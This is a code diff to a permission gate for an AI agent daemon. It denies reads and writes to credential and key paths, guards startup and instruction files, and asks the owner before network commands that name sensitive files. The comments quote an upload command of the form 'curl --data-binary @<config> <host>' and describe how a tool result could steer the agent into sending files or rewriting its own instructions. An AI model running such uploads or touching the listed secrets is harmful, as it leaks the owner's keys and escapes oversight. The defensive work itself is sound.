@@ -26,20 +26,24 @@ from pathlib import Path
 from typing import Any
 
 from prometheus.config.load import load_config_file
+from prometheus.config.local_pairing import pairing_dir
+from prometheus.config.paths import config_dir_path, data_dir_path
 from prometheus.config.shipped_defaults import (
     resolve_denied_paths, resolve_workspace_root)
 from prometheus.permissions.audit import AuditDecision, AuditLogger
 from prometheus.permissions.computer_extent import (
     COMPUTER_ACTION_KIND,
     EXTENT_TERMS,
+    SITE_TERM_INDEX,
     ComputerExtent,
 )
+from prometheus.permissions.computer_schema import SITE_UNKNOWN
 from prometheus.permissions.exfiltration import ExfiltrationDetector
 from prometheus.permissions.modes import PermissionMode, TrustLevel
 # The ONE denied-path matcher. Imported from security/ (a leaf that checker
 # may depend on) so the gate and the grep/glob prune layer share it — see
 # _check_denied_path. security/ imports nothing from permissions/, so no cycle.
-from prometheus.security.path_guard import denied_entry_matches
+from prometheus.security.path_guard import denying_entry, file_identity
 
 log = logging.getLogger(__name__)
 
@@ -156,11 +160,118 @@ _RM_RECURSIVE_FLAG = re.compile(r"(?:^|\s)-(?:-recursive\b|[A-Za-z]*[rR])")
 # name-pattern trap this repo has now hit four times (`_PATH_SHAPED`, deleted
 # in #214). `fnmatch`'s `*` spans `/` here — documented below as deliberate,
 # "broader means MORE denied" — so `/*/.ssh` covers every home at any depth.
+#
+# ⚠ THE SAME-MAC PAIRING SECRET IS ONE OF THESE. ``<pairing dir>/pair.secret``
+# (config/local_pairing.py) is what POST /api/pair/local trades for an OWNER
+# device token when the request is loopback with a loopback Host and no Origin,
+# and every agent on the same Mac is all three. ``read_file`` on it was ALLOW at
+# AUTO trust, and a ``write_file`` of a value the agent chose would be traded
+# just the same, so the directory is floored for reads AND writes: the macOS
+# default and the Linux XDG default, any home. The shell's half is the Seatbelt
+# profile (permissions/confinement.py); a directory moved by
+# PROMETHEUS_LOCAL_PAIRING_DIR is added by the gate itself, like its config file.
+#
+# ⚠ SO IS THE DEVICE REGISTRY. ``<data dir>/devices.db`` (config/paths.py) says who
+# may call the API (a sha256 of each token), who is an owner and which device may
+# run desktop tasks, and the daemon reads it live: a row written by anything but
+# the daemon is trusted at once. ``devices.db*`` covers its -wal, -shm and
+# -journal files too (a planted -wal is replayed on the next open). Reads are
+# floored with writes, as for the rest of this list; nothing an agent does needs
+# either. A data directory moved by PROMETHEUS_DATA_DIR or PROMETHEUS_CONFIG_DIR is
+# added by the gate itself, like the pairing directory. The shell's half is the
+# Seatbelt profile and the AppArmor profile (permissions/confinement.py).
 _ALWAYS_DENIED_PATHS: tuple[str, ...] = (
     "/*/.ssh",
     "/*/.gnupg",
     "/*/.config/*/*env",
+    # The credentials folder, whole: `*env` named one file, and `env.bak-<date>`, the APNs signing key
+    # (`AuthKey_<id>.p8`) and any token file beside it were readable. The configuration lives in ~/.prometheus.
+    "/*/.config/prometheus",
+    "/*/Library/Application Support/Prometheus/pairing",
+    "/*/.local/share/prometheus/pairing",
+    "/*/.prometheus/data/devices.db*",
+    "/*/.prometheus/data/cron_jobs.json*",
+    "/*/.prometheus/data/cron_history.jsonl*",
+    "/*/.prometheus/data/cron_undelivered.jsonl*",
+    "/*/.prometheus/data/cron_scheduler.pid*",
+    # The machine's private keys (node.key signs the identity challenge, instance.key is the TLS key a paired
+    # client pins) and the MCP store (servers the daemon starts at boot, outside the floor, with their own
+    # credentials). A node directory moved by PROMETHEUS_NODE_DIR, and this process's data directory, are added
+    # by the gate itself. The shell's half is permissions/confinement.py.
+    "/*/.prometheus/node",
+    "/*/.prometheus/data/mcp_servers.json*",
+    # The xAI OAuth tokens (providers/xai_oauth.py), and their .tmp side file.
+    "/*/.prometheus/xai_oauth.json*",
 )
+
+# ⚠ LAUNCH CONFIGURATION: refused for WRITES, whatever the mode, the workspace or a grant says. Reading stays
+# allowed (nothing secret is in them). What the daemon runs, or binds a conversation to, from these:
+# ``job-python/`` is first on PATH for the owner's cron jobs, which run outside the floor; ``lcm.db`` holds each
+# conversation's workspace binding (its write area) and profile binding (its tool limits); ``config_pins.yaml`` is
+# re-applied over the config at every boot, any key; an owner's restore writes what ``checkpoints/`` names. The
+# daemon writes them itself; no file tool needs to. Moved directories are added by the gate, as above.
+_ALWAYS_WRITE_DENIED_PATHS: tuple[str, ...] = (
+    "/*/.prometheus/data/job-python",
+    "/*/.prometheus/data/lcm.db*",
+    "/*/.prometheus/config_pins.yaml",
+    "/*/.prometheus/checkpoints",
+)
+
+# ⚠ WHAT STARTS PROMETHEUS: refused for WRITES, whatever the mode, the workspace or a grant says; reading stays
+# allowed. Its service files (the LaunchAgent plist, the systemd unit and its drop-in folder) and its install (a
+# deploy's venv root and clone, a pipx or ``uv tool`` install). This process's own install, wherever it is
+# (``sys.prefix``, the package folder), is added by the gate itself (``confinement.startup_dirs``). The owner's
+# installers write them, unconfined; no file tool needs to. The shell's half is permissions/confinement.py.
+_STARTUP_PATHS: tuple[str, ...] = (
+    "/*/Library/LaunchAgents/com.oaralabs.prometheus.daemon.plist",
+    "/*/.config/systemd/user/prometheus.service",
+    "/*/.config/systemd/user/prometheus.service.d",
+    "/*/prometheus-venvs",
+    "/*/prometheus-deploy/scripts",
+    "/*/prometheus-deploy/src",
+    "/*/.local/share/pipx/venvs/oara-prometheus",
+    "/*/.local/share/uv/tools/oara-prometheus",
+)
+
+
+def _this_process_startup() -> list[str]:
+    """What starts THIS process, real paths: its service files wherever the installers' overrides put them, and its
+    own install."""
+    from prometheus.permissions.confinement import startup_dirs, startup_files
+
+    return [*startup_files(), *startup_dirs()]
+
+
+def _this_process_state(*, writes: bool) -> list[str]:
+    """The floored paths THIS process uses, wherever PROMETHEUS_CONFIG_DIR, PROMETHEUS_DATA_DIR or
+    PROMETHEUS_NODE_DIR put them, resolved: for reads and writes (*writes* False), or for writes only."""
+    from prometheus.config.paths import lcm_db_path, node_dir_path
+    from prometheus.permissions.confinement import (
+        CONFIG_LAUNCH_DIRS, CONFIG_LAUNCH_FILES, JOB_SHIM_DIR_NAME, MCP_STORE_NAME, NODE_DIR_NAME, XAI_OAUTH_NAME,
+    )
+
+    cfg = config_dir_path().expanduser().resolve()
+    data = data_dir_path().expanduser().resolve()
+    if not writes:
+        return [str(cfg / NODE_DIR_NAME), str(node_dir_path().expanduser().resolve()),
+                str(data / MCP_STORE_NAME) + "*", str(cfg / XAI_OAUTH_NAME) + "*"]
+    return [str(data / JOB_SHIM_DIR_NAME), str(lcm_db_path().expanduser().resolve()) + "*",
+            *(str(cfg / n) for n in (*CONFIG_LAUNCH_FILES, *CONFIG_LAUNCH_DIRS))]
+
+
+def own_state_entries() -> list[str]:
+    """Every path a write by the daemon ON SOMEONE ELSE'S SAY must never touch: the floor for reads and writes, the
+    write floor, all of Prometheus's config directory (any home, and this process's), its data and node directories
+    and pairing directory, and the config file it loaded. For a writer that runs unconfined and is steered by stored
+    data (a checkpoint restore), so that the data cannot point it at Prometheus's own state."""
+    from prometheus.config.paths import node_dir_path
+    from prometheus.permissions.confinement import loaded_configs
+
+    out = [*_ALWAYS_DENIED_PATHS, *_ALWAYS_WRITE_DENIED_PATHS, *_STARTUP_PATHS, *_this_process_startup(),
+           "/*/.prometheus"]
+    out += [str(p.expanduser().resolve()) for p in (config_dir_path(), data_dir_path(), node_dir_path(), pairing_dir())]
+    out += list(loaded_configs())
+    return list(dict.fromkeys(out))
 
 # Tools that are always safe for read-only classification
 _READONLY_TOOLS: frozenset[str] = frozenset(
@@ -225,6 +336,13 @@ _TRUSTED_COMMAND_PATTERNS: list[str] = []
 _TRUSTED_CMD_FORBIDDEN = re.compile(r"[;&|`\n]|\$\(")
 
 
+def is_single_invocation(command: str) -> bool:
+    """False for a command a remembered grant could never match: one that chains (; & |), substitutes ($( or a
+    backtick) or spans lines. ``Grant.matches`` refuses these, so ``derive_grant`` must not offer to remember one."""
+    return not _TRUSTED_CMD_FORBIDDEN.search(command)
+
+
+
 # ---------------------------------------------------------------------------
 # Origin classification
 # ---------------------------------------------------------------------------
@@ -259,6 +377,17 @@ def origin_from_session_id(session_id: str | None) -> str:
     if any(session_id.startswith(p) for p in _USER_SESSION_PREFIXES):
         return ORIGIN_USER
     return ORIGIN_SYSTEM
+
+
+def names_a_present_person(session_id: str) -> bool:
+    """Whether *session_id* is a NAME :func:`origin_from_session_id` would read as a person present.
+
+    For refusing a name, never for classifying a turn: a scoped device may not claim such an id
+    (web/session_scope.py), because its turns run under their own session id and would otherwise be read as
+    the owner's. It can only take trust away. A turn's origin comes from :func:`origin_from_session_id` at the
+    reviewed call sites (tests/test_session_id_descriptive_only.py).
+    """
+    return session_id in _USER_SESSION_LITERALS or any(session_id.startswith(p) for p in _USER_SESSION_PREFIXES)
 
 
 # ---------------------------------------------------------------------------
@@ -317,10 +446,12 @@ class Grant:
 
     kind:
       "path_prefix"    — file_path resolves under ``value`` (file tools only).
-      "command_prefix" — bash command starts with ``value`` AND is a single
-                         simple invocation (no ; | & ` $() — same guard as the
-                         trusted allowlist, so a prefix grant can't smuggle a
-                         chained command through).
+      "command_prefix" — the bash command IS ``value`` (surrounding whitespace
+                         aside) AND is a single simple invocation (no ; | & `
+                         $() — same guard as the trusted allowlist). The name
+                         is historical: it matched by prefix until 0.9.21, and
+                         stored rows carry it, so it stays. Exact, because
+                         ``value`` is the whole command the owner approved.
       "tool"           — the tool itself, any target (produced by strict-mode
                          approvals whose reason carries no target).
       "computer_action"— a desktop action matching ``app:verb:delivery``
@@ -378,6 +509,11 @@ class Grant:
     # now set at construction by ``derive_grant``; neither is a caller's
     # responsibility.
     widened: bool | None = None
+    # WHO granted it (W4, record step): the approver's plain record
+    # ({kind, id, name}) — never the dataclass, because prometheus.yaml is
+    # written with yaml.dump and re-read with safe_load. None on grants made
+    # before this existed, and on grants built outside an approval.
+    granted_by: dict[str, str] | None = None
 
     def __post_init__(self) -> None:
         # Generated here rather than at the call site so EVERY construction
@@ -413,7 +549,15 @@ class Grant:
             # to the tool's registered name as well would mean a rename of the
             # wrapper silently revoked every stored grant — the same
             # name-coupling this whole change exists to stop relying on.
-            return bool(computer_extent) and computer_extent == self.value
+            #
+            # And never for an UNKNOWN site (``?``), even if such a grant were
+            # somehow minted: "click anything in this app, on whatever page
+            # it shows" is the widening the site term exists to stop.
+            if not computer_extent or computer_extent != self.value:
+                return False
+            terms = self.value.split(":")
+            return (len(terms) == EXTENT_TERMS
+                    and terms[SITE_TERM_INDEX] != SITE_UNKNOWN)
         if self.kind == "path_prefix":
             if tool_name != self.tool_name or not file_path:
                 return False
@@ -426,9 +570,20 @@ class Grant:
         if self.kind == "command_prefix":
             if tool_name != "bash" or not command:
                 return False
-            if _TRUSTED_CMD_FORBIDDEN.search(command):
+            if not is_single_invocation(command):
                 return False  # single-invocation guard, same as trusted list
-            return command.startswith(self.value)
+            # EXACT, not a prefix. `value` is the whole command the owner was shown and approved
+            # (derive_grant: "grant that exact command"), and `startswith` let anything longer ride on that
+            # approval: `echo hi` also allowed `echo hi > ~/.zshrc` and `echo history`, and an empty value
+            # allowed every command, because the guard above does not reject redirections, extra arguments or
+            # a longer word. The kind's name stays `command_prefix` because stored rows say so; an operator who
+            # wants a pattern writes an anchored regex in `security.allowed_commands`.
+            #
+            # BYTE FOR BYTE, with no trimming. `str.strip()` also removes \r, \x0b, \x0c, \x1c-\x1f, \x85,
+            # \xa0 and the Unicode spaces, none of which the shell treats as a blank: `bash deploy.sh\x0c`
+            # ran a different file than the one approved. A trailing space or tab costs one prompt, which is
+            # the safe side of the same rule.
+            return bool(self.value.strip()) and command == self.value
         return False
 
     def to_config_dict(self) -> dict:
@@ -447,6 +602,9 @@ class Grant:
             # their shape when there is nothing to say.
             **({"widened": self.widened}
                if self.widened is not None else {}),
+            # Same rule: written only when known.
+            **({"granted_by": dict(self.granted_by)}
+               if self.granted_by is not None else {}),
         }
 
     @classmethod
@@ -466,12 +624,24 @@ class Grant:
             # dropped grant costs one prompt; a mis-read one costs the
             # property the term was added for.
             value = str(d.get("value", ""))
-            if len(value.split(":")) != EXTENT_TERMS:
+            terms = value.split(":")
+            if len(terms) != EXTENT_TERMS:
+                # A four-term row predates the SITE term (computer-use v1.1):
+                # it was minted as "this app, on any page it shows", and
+                # reading it as "-" would narrow it by guesswork while reading
+                # it as any site keeps the widening. Neither is safe.
                 log.warning(
                     "dropping a stored computer_action grant whose value %r "
-                    "does not carry %d terms (target:app:verb:delivery) — it "
-                    "cannot be interpreted safely; re-grant it",
+                    "does not carry %d terms (target:app:site:verb:delivery) "
+                    "— it cannot be interpreted safely; re-grant it",
                     value, EXTENT_TERMS,
+                )
+                return None
+            if terms[SITE_TERM_INDEX] == SITE_UNKNOWN:
+                log.warning(
+                    "dropping a stored computer_action grant whose site is "
+                    "UNKNOWN (%r) — such a grant could cover any site",
+                    value,
                 )
                 return None
         # scope is hardcoded, not read: anything in the config file IS
@@ -492,6 +662,10 @@ class Grant:
             # relabel every pre-existing directory grant as an exact-file one.
             widened=(
                 bool(d["widened"]) if "widened" in d else None
+            ),
+            granted_by=(
+                {str(k): str(v) for k, v in d["granted_by"].items()}
+                if isinstance(d.get("granted_by"), dict) else None
             ),
         )
 
@@ -534,10 +708,10 @@ class Grant:
                     f"{self.tool_name} on {self.value} and anything under it"
                 )
         elif self.kind == "command_prefix":
-            what = f"any bash command starting with {self.value!r}"
+            what = f"the bash command {self.value!r}, exactly"
         elif self.kind == COMPUTER_ACTION_KIND:
             # Rendered from the STORED value, not from a live ComputerExtent:
-            # a grant read back from config has only its four terms, and the
+            # a grant read back from config has only its five terms, and the
             # description an operator is shown on revoke must be the same
             # sentence they consented to. Wide grants have to READ wide — see
             # computer_extent.ComputerExtent.describe, whose phrasing this
@@ -557,9 +731,10 @@ class Grant:
                 from prometheus.permissions.computer_extent import (
                     ComputerExtent as _CE,
                 )
-                target, app, verb, delivery = terms
+                target, app, site, verb, delivery = terms
                 what = _CE(
-                    target=target, app=app, verb=verb, delivery=delivery
+                    target=target, app=app, verb=verb, delivery=delivery,
+                    site=site,
                 ).describe()
         else:  # pragma: no cover - kind is validated at construction
             what = f"{self.kind} {self.value}"
@@ -613,6 +788,65 @@ def _normalise_denied_path(entry: str) -> str:
     if _is_glob(expanded):
         return expanded
     return str(Path(expanded).resolve())
+
+
+def _rm_would_remove(target: Path, root: Path, *, follow: bool) -> bool:
+    """Whether ``rm -r <target>`` would remove ``root`` itself, by file identity.
+
+    The roots were compared as spelled: a workspace root is stored resolved,
+    ``/``, ``~`` and ``~/.prometheus`` only expanded, and the operand is
+    neither. So on macOS a workspace configured as ``/tmp/ws`` (stored as
+    ``/private/tmp/ws``) was not protected from ``rm -rf /tmp/ws``, and with
+    ``$HOME`` behind a symlink, ``rm -rf`` of its real path was not stopped
+    (WP-X.27). Compared by (device, inode) instead, as #574's guard compares.
+
+    ``rm`` removes a symlink operand, not what it points at, unless the
+    operand ends in ``/``. So the operand is taken as rm will act on it, and
+    the root in both forms: the link itself and the directory it names.
+    """
+    operand = file_identity(target, follow_symlinks=follow)
+    if operand is None:
+        return False  # nothing there for rm to remove
+    return operand in (file_identity(root), file_identity(root, follow_symlinks=False))
+
+
+def load_configured_grants(security_cfg: dict | None) -> list[Grant]:
+    """The ``security.grants`` rows of a security config section, as :class:`Grant` objects.
+
+    The ONE reader of that key. ``SecurityGate.from_config`` and the daemon's own factory
+    (``__main__.create_security_gate``) both call it; until they did, the daemon built its gate without any grants,
+    so a remembered approval (``/approve always``) and a hand-written row were written to the file and then ignored
+    at every boot. A row that is not a mapping, names no kind this gate knows, or cannot be read (a bad timestamp) is skipped.
+
+    Said at boot, because a grant changes what the gate allows and one written months ago comes back with it. The
+    line carries each grant's id, kind and tool, never its value: a ``command_prefix`` value is a command, and
+    commands can carry secrets. ``/grants`` shows the rest, and ``/revoke`` removes one.
+    """
+    rows = (security_cfg or {}).get("grants") or []
+    grants: list[Grant] = []
+    for position, row in enumerate(rows, start=1):
+        if not isinstance(row, dict):
+            continue
+        try:
+            grant = Grant.from_config_dict(row)
+        except (TypeError, ValueError) as exc:
+            # A hand-edited timestamp (`created_at: yesterday`, or an unquoted date YAML turns into a date object)
+            # raises here. A grant that cannot be read is a prompt that comes back, never a daemon that will not
+            # start. The warning names the row, not its values.
+            log.warning(
+                "Skipped security.grants row %d%s: it could not be read (%s), so the call it was meant to silence "
+                "will ask again", position, f" (id {row['id']})" if row.get("id") else "", type(exc).__name__)
+            continue
+        if grant is not None:
+            grants.append(grant)
+    if grants:
+        log.info(
+            "Loaded %d approval grant(s) from security.grants; each silences the prompt for what it names "
+            "(/grants lists them, /revoke removes one): %s",
+            len(grants),
+            "; ".join(f"{g.grant_id} {g.kind} {g.tool_name or '-'}" for g in grants),
+        )
+    return grants
 
 
 def _splice_grants(original: str, grants: list) -> str:
@@ -758,6 +992,46 @@ class SecurityGate:
             resolved_cfg = str(Path(config_path).expanduser().resolve())
             if resolved_cfg not in self._denied_paths:
                 self._denied_paths.append(resolved_cfg)
+            # And the shell's half: a model's shell must not rewrite it either (permissions/confinement.py).
+            from prometheus.permissions.confinement import protect_loaded_config
+            protect_loaded_config(resolved_cfg)
+        # TRUSTED STATE (permissions/confinement.py): a file tool's WRITE to the config directory's identity files,
+        # MEMORY.md, USER.md or skills asks the owner, always. Any home, and this process's own config directory.
+        from prometheus.permissions.confinement import TRUSTED_DIRS, TRUSTED_FILES
+        cfg_dirs = ["/*/.prometheus", str(config_dir_path().expanduser().resolve())]
+        self._trusted_paths: list[str] = [f"{d}/{n}" for d in cfg_dirs for n in (*TRUSTED_FILES, *TRUSTED_DIRS)]
+        # The same property for the same-Mac pairing secret: the floor names the
+        # default places, and this is the directory THIS process would mint
+        # into, wherever PROMETHEUS_LOCAL_PAIRING_DIR or XDG_DATA_HOME put it.
+        resolved_pairing = str(pairing_dir().expanduser().resolve())
+        if resolved_pairing not in self._denied_paths:
+            self._denied_paths.append(resolved_pairing)
+        # And the device registry THIS process reads, wherever the data directory is.
+        resolved_registry = str(data_dir_path().expanduser().resolve() / "devices.db") + "*"
+        if resolved_registry not in self._denied_paths:
+            self._denied_paths.append(resolved_registry)
+        # The scheduled-jobs files this process reads, wherever the data directory is — by prefix, so the
+        # schedule's .tmp and .corrupt side files are covered too.
+        from prometheus.permissions.confinement import DATA_TRUSTED_FILES
+        for _cron in DATA_TRUSTED_FILES:
+            _p = str(data_dir_path().expanduser().resolve() / _cron) + "*"
+            if _p not in self._denied_paths:
+                self._denied_paths.append(_p)
+        # The node keys and the MCP store this process reads, and its launch configuration (writes only).
+        for _p in _this_process_state(writes=False):
+            if _p not in self._denied_paths:
+                self._denied_paths.append(_p)
+        # A file tool never reads another name (a hard link) for anything on this list (security/safe_fs.py).
+        from prometheus.security.safe_fs import register_read_floor
+        register_read_floor(self._denied_paths)
+        self._write_denied_paths: list[str] = list(_ALWAYS_WRITE_DENIED_PATHS)
+        for _p in _this_process_state(writes=True):
+            if _p not in self._write_denied_paths:
+                self._write_denied_paths.append(_p)
+        self._startup_paths: list[str] = list(_STARTUP_PATHS)
+        for _p in _this_process_startup():
+            if _p not in self._startup_paths:
+                self._startup_paths.append(_p)
         self._config_path = config_path
         # MULTI-ROOT. A single root did not survive contact: of 871 recorded
         # file-tool calls on the live box only 16 were under ~/projects, so a
@@ -773,6 +1047,8 @@ class SecurityGate:
                 Path(w).expanduser().resolve() for w in workspace_root if w
             )
         self._mode = PermissionMode(mode) if isinstance(mode, str) else mode
+        # What config said at start: `/gate on` comes back to THIS, not to "default".
+        self._configured_mode = self._mode
 
         # Sprint 11: optional audit + exfiltration
         self._audit = audit_logger
@@ -783,8 +1059,9 @@ class SecurityGate:
 
         # Approval grants: remembered approvals. Session grants live in memory
         # only; persistent grants are also written to prometheus.yaml by
-        # persist_grant() and re-loaded at construction (from_config reads
-        # security.grants). Evaluated after every DENY-tier check, so they can
+        # persist_grant() and re-loaded at construction (load_configured_grants
+        # reads security.grants, for from_config and the daemon alike). Evaluated
+        # after every DENY-tier check, so they can
         # only suppress APPROVE-tier prompts, never resurrect a blocked call.
         self._grants: list[Grant] = list(grants or [])
 
@@ -854,12 +1131,7 @@ class SecurityGate:
             mode=sec.get("permission_mode", "default"),
             audit_logger=audit_logger,
             exfiltration_detector=exfil_detector,
-            grants=[
-                g for g in (
-                    Grant.from_config_dict(d) for d in (sec.get("grants") or [])
-                    if isinstance(d, dict)
-                ) if g is not None
-            ],
+            grants=load_configured_grants(sec),
         )
 
     # ------------------------------------------------------------------
@@ -906,10 +1178,14 @@ class SecurityGate:
     def current_mode(self) -> PermissionMode:
         return self._mode
 
+    def configured_mode(self) -> PermissionMode:
+        """The mode the gate was built with (security.permission_mode), whatever ``set_mode`` did since."""
+        return self._configured_mode
+
     def _mode_trust_level(self) -> int:
         if self._mode == PermissionMode.AUTONOMOUS:
             return TrustLevel.AUTONOMOUS
-        if self._mode == PermissionMode.STRICT:
+        if self._mode in (PermissionMode.STRICT, PermissionMode.CAUTIOUS):
             return TrustLevel.APPROVE
         return TrustLevel.AUTO
 
@@ -950,8 +1226,9 @@ class SecurityGate:
 
         ``origin``:
           ``"user"``    — request comes from a present human (Telegram, CLI,
-                          Web). Bash commands skip ExfiltrationDetector and
-                          network/install approve-patterns. Always-blocked
+                          Web). Bash commands skip the network/install
+                          approve-patterns; an ExfiltrationDetector match asks
+                          (refused in AUTONOMOUS) instead of being refused. Always-blocked
                           patterns and denied_commands STILL refuse; the
                           write_file workspace gate still applies, as an
                           approval prompt rather than a refusal.
@@ -977,17 +1254,70 @@ class SecurityGate:
         globs, ``sh -c``.
         """
         is_user = (origin == ORIGIN_USER)
+        # A DESKTOP ACTION is recognised by its schema (the caller passes the
+        # extent it assembled, or the reason it could not), never by its name.
+        is_computer = computer_action is not None or bool(computer_unknown)
 
-        # Sprint 11: exfiltration check (system origin only — when the user
-        # is not in the loop, network+sensitive-file combos are still blocked.
-        # User-initiated bash bypasses exfil per the trust model: a present
-        # human is responsible for what they ask the agent to send.)
-        if not is_user and self._exfil and tool_name == "bash" and command:
+        # Exfiltration check: a network command that names a sensitive file (a key, a credentials file,
+        # Prometheus's own config). At system origin it is refused, as since Sprint 11. At user origin it used
+        # to be skipped ("a present human is responsible for what they ask the agent to send"), but an owner
+        # turn is not only the owner's words: after a tool result the model may be choosing the command for
+        # whoever wrote that result, and `curl --data-binary @<config> <host>` then ran with no prompt. So an
+        # owner turn now ASKS, every time, before a remembered grant can cover it, and refuses in AUTONOMOUS
+        # (the mode asks nothing, and this is not an approval tier it may waive). Approval rather than refusal
+        # in an owner turn because the detector's patterns also match legitimate owner work (an mTLS client
+        # key, copying a deploy key the owner asked to copy).
+        if self._exfil and tool_name == "bash" and command:
             exfil_match = self._exfil.check_command(command)
-            if exfil_match:
+            if exfil_match and (not is_user or self._mode == PermissionMode.AUTONOMOUS):
                 reason = f"Exfiltration blocked: {exfil_match.reason}"
                 self._audit_log(tool_name, AuditDecision.DENY, reason, command)
                 return PermissionDecision.deny(reason)
+            if exfil_match:
+                # The floor first: an always-blocked pattern or a denied_commands entry in the same line is refused,
+                # as it would be without the upload (appending an upload must never make a refused command askable).
+                floor = self._check_blocked_command(command)
+                if floor:
+                    self._audit_log(tool_name, AuditDecision.DENY, floor, command)
+                    return PermissionDecision.deny(floor)
+                from prometheus.permissions.audit import AuditLogger
+                from prometheus.permissions.exfiltration import (
+                    SENSITIVE_UPLOAD_PREFIX,
+                    came_from_content,
+                    destination_hosts,
+                    reroutes,
+                    unread_destination,
+                )
+
+                hosts = destination_hosts(command)
+                if not hosts:
+                    where = "not recognised from the command line"
+                elif len(hosts) == 1:
+                    where = hosts[0]
+                else:
+                    where = "several: " + ", ".join(hosts) + " (the command names more than one; read it)"
+                if unread_destination(command):
+                    where += ("; the command also gives curl or wget a destination that cannot be read as a host "
+                              "here, so read the command")
+                if reroutes(command):
+                    where += "; the command reroutes the connection (--resolve, --connect-to or a proxy), so the "
+                    where += "real address may differ"
+                # repr, as every other reason in the gate: a newline, an escape or a direction mark in the command
+                # cannot make a line of its own in the prompt. Secrets in the line are masked as in the argument view.
+                shown = AuditLogger.redact_for_consent(command)
+                reason = (f"{SENSITIVE_UPLOAD_PREFIX} ({exfil_match.reason}).\n"
+                          f"Command: {shown!r}\n"
+                          f"Destination: {where}")
+                if came_from_content(command, hosts):
+                    reason += ("\nWARNING: this request matches content the agent read (a tool result or a message "
+                               "that is not yours), not something you asked for. Approve only if you meant to send "
+                               "this file there.")
+                self._audit_log(tool_name, AuditDecision.CONFIRM_PENDING, reason, command)
+                # No command in the target: derive_grant then has no extent and mints nothing, so the prompt offers
+                # no lasting scope. A grant could never cover this check (it runs before grants), and offering
+                # /remember for it would be consent under a false description.
+                self._remember_approve_target(reason, file_path=None, command=None)
+                return PermissionDecision.approve(reason)
 
         # AUTONOMOUS mode: suppress the APPROVAL tiers — never the FLOOR.
         #
@@ -1003,7 +1333,54 @@ class SecurityGate:
         # deliberately still `_is_always_blocked` here, not
         # `_check_blocked_command`, so denied_commands stays a policy the mode
         # can waive while the always-blocked patterns cannot be.
-        if self._mode == PermissionMode.AUTONOMOUS:
+        #
+        # ⚠ AND IT DOES NOT WAIVE DESKTOP CONSENT (computer-use v1.1, D1).
+        # This branch used to return ALLOW before the computer rule below was
+        # reached, so under `/gate off` a known extent and an unknown one were
+        # both allowed — clicks AND typed text, unprompted, with the payload
+        # rule never consulted. A computer action's consent is not a mode: it
+        # falls through to the same grants check and the same computer rule
+        # as in DEFAULT, so `/gate off` neither waives nor tightens it.
+        # Ordinary tools are untouched — tests/test_gate_computer_floor.py
+        # holds them to a golden table captured before this line existed.
+        # TRUSTED STATE and PROJECT INSTRUCTION FILES. A write to Prometheus's own config, identity files, memory
+        # or skills — or to a project instruction file the assembler loads (PROMETHEUS.md, CLAUDE.md, AGENTS.md and
+        # the rest, from the session's workspace upward, into the next run's system prompt, so a write to one is a
+        # write to the agent's own future instructions) — asks the owner, whatever the mode, the workspace or a
+        # remembered grant says. Before the AUTONOMOUS return and before grants, for that reason; after ONE floor
+        # check, so a denied path (the config file) is still refused outright.
+        writes = path_is_write if path_is_write is not None else not is_read_only
+        if file_path and writes:
+            from prometheus.context.prometheusmd import is_instruction_file
+
+            reason = self._check_denied_path(file_path)
+            if reason:
+                self._audit_log(tool_name, AuditDecision.DENY, reason, file_path)
+                return PermissionDecision.deny(reason)
+            launch = denying_entry(str(Path(file_path).expanduser().resolve()), self._write_denied_paths)
+            if launch is not None:
+                reason = (f"{file_path} is Prometheus's launch configuration ({launch!r}): only the daemon writes it")
+                self._audit_log(tool_name, AuditDecision.DENY, reason, file_path)
+                return PermissionDecision.deny(reason)
+            startup = denying_entry(str(Path(file_path).expanduser().resolve()), self._startup_paths)
+            if startup is not None:
+                reason = (f"{file_path} is part of what starts Prometheus ({startup!r}): its service files and its "
+                          f"install are written by its installers, never by an agent tool")
+                self._audit_log(tool_name, AuditDecision.DENY, reason, file_path)
+                return PermissionDecision.deny(reason)
+            trusted = denying_entry(str(Path(file_path).expanduser().resolve()), self._trusted_paths)
+            if trusted is not None:
+                reason = (f"{file_path} is Prometheus's trusted state (its config, identity files, memory, skills "
+                          f"or agent profiles): a write there needs the owner's approval")
+                self._audit_log(tool_name, AuditDecision.CONFIRM_PENDING, reason, file_path)
+                return PermissionDecision.approve(reason)
+            if is_instruction_file(Path(file_path).expanduser()):
+                reason = (f"{file_path} is a project instruction file, loaded into the agent's prompt on its next "
+                          f"run: a write there needs the owner's approval")
+                self._audit_log(tool_name, AuditDecision.CONFIRM_PENDING, reason, file_path)
+                return PermissionDecision.approve(reason)
+
+        if self._mode == PermissionMode.AUTONOMOUS and not is_computer:
             if command and self._is_always_blocked(command):
                 reason = f"Blocked command pattern: {command!r}"
                 self._audit_log(tool_name, AuditDecision.DENY, reason, command)
@@ -1035,10 +1412,16 @@ class SecurityGate:
         # every DENY-tier check, before the APPROVE tier — a grant can silence
         # a prompt, never resurrect a block.
         if self._grants:
+            # ⚠ ONLY AN EXACT `computer_action` GRANT MAY SILENCE A DESKTOP
+            # ACTION (D18). A legacy `tool` grant naming a computer tool —
+            # `security.grants` still loads `kind: tool` rows — matched EVERY
+            # call of it by name: any app, and even an extent this gate could
+            # not assemble. For an ordinary tool nothing changes.
             matched = next(
                 (g for g in self._grants
-                 if g.matches(tool_name, file_path, command,
-                              computer_action.value if computer_action else None)),
+                 if (not is_computer or g.kind == COMPUTER_ACTION_KIND)
+                 and g.matches(tool_name, file_path, command,
+                               computer_action.value if computer_action else None)),
                 None,
             )
             if matched is not None:
@@ -1154,8 +1537,8 @@ class SecurityGate:
         # (Dropping this cost 23 test failures across cron, denied-paths and
         # the grant-floor invariant before it was put back.)
         if file_path and self._write_boundary_applies(is_read_only, path_is_write):
-            if self._mode == PermissionMode.STRICT:
-                reason = f"{tool_name} requires confirmation in strict mode"
+            if self._mode in (PermissionMode.STRICT, PermissionMode.CAUTIOUS):
+                reason = f"{tool_name} requires confirmation in {self._mode.value} mode"
                 self._audit_log(tool_name, AuditDecision.CONFIRM_PENDING, reason)
                 self._remember_approve_target(reason, file_path=file_path, command=command)
                 return PermissionDecision.approve(reason)
@@ -1176,6 +1559,17 @@ class SecurityGate:
                 "Auto-allowed (trusted command pattern)", command,
             )
             return PermissionDecision.allow(level=TrustLevel.AUTO)
+
+        # --- LEVEL 1: cautious — EVERY shell command the model runs → APPROVE, in BOTH origins. In a turn the
+        # owner started, the owner asked for the turn; the model wrote the command. This used to skip user origin,
+        # so a write the gate held for approval could go through the shell unasked instead. New app installs start
+        # here: on macOS the daemon has no shell floor, so the prompt is the protection. A remembered grant (checked
+        # earlier) and the operator's trusted-command allowlist (just above) still apply.
+        if tool_name == "bash" and self._mode == PermissionMode.CAUTIOUS:
